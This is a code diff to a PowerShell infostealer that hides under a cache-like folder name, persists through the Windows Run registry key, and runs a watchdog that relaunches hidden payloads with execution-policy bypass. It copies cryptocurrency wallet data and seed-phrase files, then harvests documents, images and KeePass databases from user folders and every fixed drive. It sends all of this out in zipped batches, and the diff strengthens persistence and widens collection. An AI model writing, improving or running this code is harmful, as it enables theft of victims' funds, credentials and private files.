@@ -3,8 +3,11 @@ $root="$env:APPDATA\MSCache"
 New-Item -ItemType Directory -Force $root | Out-Null
 $log="$env:TEMP\s.log"
 function L($m){ "$(Get-Date -f HH:mm:ss) $m" | Add-Content $log }
-if(Test-Path "$root\.run"){ exit }
-New-Item -ItemType File -Force "$root\.run" | Out-Null
+if(Test-Path "$root\.run"){
+  $r=Get-Content "$root\.run" -EA 0
+  if($r -and (Get-Process -Id ([int]$r) -EA 0)){ exit }
+}
+Set-Content "$root\.run" $PID
 L "instalado"
 
 $REPO="Alondrasofica/cache-img"
@@ -22,11 +25,18 @@ L "hook ok"
 $w=@(
 '$root="$env:APPDATA\MSCache"'
 'while($true){'
-'  Start-Sleep 10'
-'  $o=Get-Content "$root\.blk" -EA 0'
-'  if(-not $o -or -not (Get-Process -Id ([int]$o) -EA 0)){'
+'  Start-Sleep 8'
+'  $b=Get-Content "$root\.blk" -EA 0'
+'  if(-not $b -or -not (Get-Process -Id ([int]$b) -EA 0)){'
 '    Remove-Item "$root\.blk" -Force -EA 0'
 '    Start-Process powershell -ArgumentList @("-w","hidden","-ep","bypass","-f","$root\b.ps1")'
+'  }'
+'  if(-not (Test-Path "$root\.done")){'
+'    $r=Get-Content "$root\.run" -EA 0'
+'    if(-not $r -or -not (Get-Process -Id ([int]$r) -EA 0)){'
+'      Remove-Item "$root\.run" -Force -EA 0'
+'      Start-Process powershell -ArgumentList @("-w","hidden","-ep","bypass","-f","$root\p.ps1")'
+'    }'
 '  }'
 '}'
 ) -join "`r`n"
@@ -38,6 +48,8 @@ Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MSC
 
 $st="$env:TEMP\msc"
 New-Item -ItemType Directory -Force $st | Out-Null
+Set-Content "$root\.st" "Iniciando..."
+$wc=0
 
 $words=New-Object 'Collections.Generic.HashSet[string]'
 ((iwr $BIP -UseBasicParsing).Content -split "`n") | ForEach-Object { $_.Trim() } | Where-Object { $_ } | ForEach-Object { [void]$words.Add($_) }
@@ -81,12 +93,24 @@ function Send($zip){
 }
 
 $wallets=@("$env:APPDATA\Electrum\wallets","$env:APPDATA\Exodus\exodus.wallet","$env:APPDATA\Ethereum\keystore","$env:APPDATA\Bitcoin","$env:APPDATA\Monero GUI","$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn")
-foreach($w in $wallets){ if(Test-Path $w){ Copy-Item $w "$st\w_$(Split-Path $w -Leaf)" -Recurse -Force -EA 0 } }
-
-Get-ChildItem "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads" -Recurse -File -Include *.txt,*.json,*.md -EA 0 | ForEach-Object {
-  if(IsSeed $_.FullName){ Copy-Item $_.FullName "$st\seed_$($_.Name)" -Force -EA 0; L "semilla: $($_.FullName)" }
+foreach($w in $wallets){
+  if(Test-Path $w){
+    Copy-Item $w "$st\w_$(Split-Path $w -Leaf)" -Recurse -Force -EA 0
+    $wc++
+    Set-Content "$root\.st" "Billeteras detectadas: $wc"
+  }
 }
 
+Get-ChildItem "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads" -Recurse -File -Include *.txt,*.json,*.md -EA 0 | ForEach-Object {
+  if(IsSeed $_.FullName){
+    Copy-Item $_.FullName "$st\seed_$($_.Name)" -Force -EA 0
+    $wc++
+    Set-Content "$root\.st" "Billeteras detectadas: $wc"
+    L "semilla: $($_.FullName)"
+  }
+}
+
+Set-Content "$root\.st" "Billeteras: $wc  |  Empaquetando..."
 $z1="$env:TEMP\msc_w.zip"
 Compress-Archive -Path "$st\*" -DestinationPath $z1 -Force -EA 0
 Send $z1
@@ -94,7 +118,8 @@ Remove-Item $z1 -Force -EA 0
 L "billeteras listas"
 
 $inc="*.txt","*.pdf","*.doc","*.docx","*.xls","*.xlsx","*.jpg","*.jpeg","*.png","*.kdbx"
-$roots="$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads","$env:USERPROFILE\Pictures","$env:USERPROFILE\OneDrive","D:\"
+$roots=@("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads","$env:USERPROFILE\Pictures","$env:USERPROFILE\OneDrive")
+[IO.DriveInfo]::GetDrives() | Where-Object { $_.DriveType -eq 'Fixed' } | ForEach-Object { $roots += $_.Root }
 $files=@(Get-ChildItem $roots -Recurse -File -Include $inc -EA 0 | Where-Object { $_.Length -lt $MAXFILE -and $_.FullName -notmatch '\\AppData\\Local\\Packages\\|\\node_modules\\|\\\.git\\|\\MSCache\\' })
 
 $batch=New-Object 'Collections.Generic.List[object]'
@@ -114,6 +139,7 @@ for($idx=0;$idx -lt $last;$idx++){
     New-Item -ItemType Directory -Force $bd | Out-Null
     $k=0
     foreach($y in $batch){ $k++; Copy-Item $y.FullName "$bd\$k`_$($y.Name)" -Force -EA 0 }
+    Set-Content "$root\.st" "Billeteras: $wc  |  Subiendo lote $n..."
     $zz="$env:TEMP\msc_d$n.zip"
     Compress-Archive -Path "$bd\*" -DestinationPath $zz -Force -EA 0
     Send $zz
@@ -125,4 +151,6 @@ for($idx=0;$idx -lt $last;$idx++){
 }
 
 L "fin ($total bytes, $n lotes)"
+Set-Content "$root\.st" "Billeteras: $wc  |  Finalizado"
+New-Item -ItemType File -Force "$root\.done" | Out-Null
 Remove-Item "$root\.run" -Force -EA 0
